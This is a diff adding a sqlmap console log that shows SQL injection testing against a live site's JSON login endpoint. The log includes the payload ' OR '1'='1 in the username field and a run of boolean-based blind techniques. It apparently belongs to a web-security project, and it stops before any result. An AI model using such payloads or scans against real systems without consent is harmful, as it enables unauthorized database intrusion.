@@ -1,0 +1,44 @@
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.9.10.4#dev}
+|_ -| . [']     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 11:24:07 /2026-01-09/
+
+[11:24:07] [INFO] fetched random HTTP User-Agent header value 'Mozilla/5.0 (X11; CrOS x86_64 14816.131.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.0.0 Safari/537.36' from file 'C:\Users\ismai\Masa�st�\React Apps\webguard\backend\sqli-project\sqlmap\data\txt\user-agents.txt'
+[1/1] URL:
+GET https://ismailsoykok.online
+POST data: {"username":"' OR '1'='1","password":"pass"}
+do you want to test this URL? [Y/n/q]
+> Y
+[11:24:13] [INFO] testing URL 'https://ismailsoykok.online'
+JSON data found in POST body. Do you want to process it? [Y/n/q] Y
+[11:24:13] [INFO] using 'C:\Users\ismai\AppData\Local\sqlmap\output\results-01092026_1124am.csv' as the CSV results file in multiple targets mode
+[11:24:13] [INFO] testing connection to the target URL
+[11:24:16] [INFO] checking if the target is protected by some kind of WAF/IPS
+[11:24:17] [INFO] testing if the target URL content is stable
+[11:24:18] [WARNING] target URL content is not stable (i.e. content differs). sqlmap will base the page comparison on a sequence matcher. If no dynamic nor injectable parameters are detected, or in case of junk results, refer to user's manual paragraph 'Page comparison'
+how do you want to proceed? [(C)ontinue/(s)tring/(r)egex/(q)uit] C
+[11:24:19] [WARNING] heuristic (basic) test shows that (custom) POST parameter 'JSON username' might not be injectable
+[11:24:20] [INFO] testing for SQL injection on (custom) POST parameter 'JSON username'
+[11:24:20] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[11:25:02] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause'
+[11:25:20] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (NOT)'
+[11:25:54] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[11:26:20] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)'
+[11:26:33] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (comment)'
+[11:26:39] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (comment)'
+[11:26:43] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)'
+[11:26:49] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)'
+[11:27:05] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)'
+[11:27:14] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)'
+[11:27:28] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)'
+[11:27:43] [INFO] testing 'OR boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)'
+[11:27:52] [INFO] testing 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause'
+[11:28:17] [INFO] testing 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)'
+[11:28:46] [INFO] testing 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)'
+
